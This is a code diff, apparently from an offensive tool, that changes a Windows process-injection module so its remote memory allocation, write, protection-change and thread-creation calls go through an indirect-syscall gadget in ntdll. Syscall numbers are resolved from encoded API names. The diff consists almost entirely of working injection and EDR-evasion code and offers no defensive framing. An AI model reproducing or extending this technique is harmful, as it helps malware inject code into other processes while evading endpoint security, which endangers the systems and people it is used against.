@@ -91,6 +91,8 @@ typedef struct inj_apis_s {
     uint32_t ssn_write;
     uint32_t ssn_protect;
     uint32_t ssn_thread;
+    /* Indirect-syscall gadget (`syscall; ret` in ntdll); 0 = fall back. */
+    uintptr_t gadget;
 } inj_apis_s;
 
 /* void* -> typed function pointer via union punning (no cast, no warning). */
@@ -161,6 +163,7 @@ static bool inj_resolve(inj_apis_s *apis) {
     apis->ssn_write = inj_resolve_ssn(INJ_E_NT_WRITE_VM, sizeof(INJ_E_NT_WRITE_VM));
     apis->ssn_protect = inj_resolve_ssn(INJ_E_NT_PROTECT_VM, sizeof(INJ_E_NT_PROTECT_VM));
     apis->ssn_thread = inj_resolve_ssn(INJ_E_NT_CREATE_THREAD, sizeof(INJ_E_NT_CREATE_THREAD));
+    apis->gadget = wr_sys_resolve_gadget();
 
     /*
      * Diagnostic toggle: FS_DISABLE_SYSCALLS forces the kernel32 fallback so a
@@ -186,10 +189,10 @@ static bool inj_resolve(inj_apis_s *apis) {
  * host tests working, where ntdll has no syscall prologue. */
 static LPVOID inj_alloc_remote(const inj_apis_s *apis, HANDLE process, LPVOID base,
                                SIZE_T size, DWORD alloc_type, DWORD protect) {
-    if (apis->ssn_alloc != 0U) {
+    if (apis->ssn_alloc != 0U && apis->gadget != 0U) {
         LPVOID region = base;
         SIZE_T region_size = size;
-        const int32_t status = wr_sys_dispatch(apis->ssn_alloc, (uintptr_t)process,
+        const int32_t status = wr_sys_dispatch(apis->gadget, apis->ssn_alloc, (uintptr_t)process,
                                                (uintptr_t)&region, 0U, (uintptr_t)&region_size,
                                                (uintptr_t)alloc_type, (uintptr_t)protect);
         return status >= 0 ? region : NULL;
@@ -199,9 +202,9 @@ static LPVOID inj_alloc_remote(const inj_apis_s *apis, HANDLE process, LPVOID ba
 
 static BOOL inj_write_remote(const inj_apis_s *apis, HANDLE process, LPVOID base, LPCVOID buffer,
                              SIZE_T size, SIZE_T *written) {
-    if (apis->ssn_write != 0U) {
+    if (apis->ssn_write != 0U && apis->gadget != 0U) {
         SIZE_T bytes = 0U;
-        const int32_t status = wr_sys_dispatch(apis->ssn_write, (uintptr_t)process,
+        const int32_t status = wr_sys_dispatch(apis->gadget, apis->ssn_write, (uintptr_t)process,
                                                (uintptr_t)base, (uintptr_t)buffer,
                                                (uintptr_t)size, (uintptr_t)&bytes, 0U);
         if (written != NULL) {
@@ -214,11 +217,11 @@ static BOOL inj_write_remote(const inj_apis_s *apis, HANDLE process, LPVOID base
 
 static BOOL inj_protect_remote(const inj_apis_s *apis, HANDLE process, LPVOID base, SIZE_T size,
                                DWORD new_protect, PDWORD old_protect) {
-    if (apis->ssn_protect != 0U) {
+    if (apis->ssn_protect != 0U && apis->gadget != 0U) {
         LPVOID region = base;
         SIZE_T region_size = size;
         DWORD old = 0U;
-        const int32_t status = wr_sys_dispatch(apis->ssn_protect, (uintptr_t)process,
+        const int32_t status = wr_sys_dispatch(apis->gadget, apis->ssn_protect, (uintptr_t)process,
                                                (uintptr_t)&region, (uintptr_t)&region_size,
                                                (uintptr_t)new_protect, (uintptr_t)&old, 0U);
         if (old_protect != NULL) {
@@ -231,9 +234,10 @@ static BOOL inj_protect_remote(const inj_apis_s *apis, HANDLE process, LPVOID ba
 
 static HANDLE inj_create_thread_remote(const inj_apis_s *apis, HANDLE process,
                                        void *start, void *argument) {
-    if (apis->ssn_thread != 0U) {
+    if (apis->ssn_thread != 0U && apis->gadget != 0U) {
         HANDLE thread = NULL;
-        const int32_t status = wr_sys_create_thread(apis->ssn_thread, (uintptr_t)&thread,
+        const int32_t status = wr_sys_create_thread(apis->gadget, apis->ssn_thread,
+                                                    (uintptr_t)&thread,
                                                     (uintptr_t)THREAD_ALL_ACCESS,
                                                     (uintptr_t)process, (uintptr_t)start,
                                                     (uintptr_t)argument);
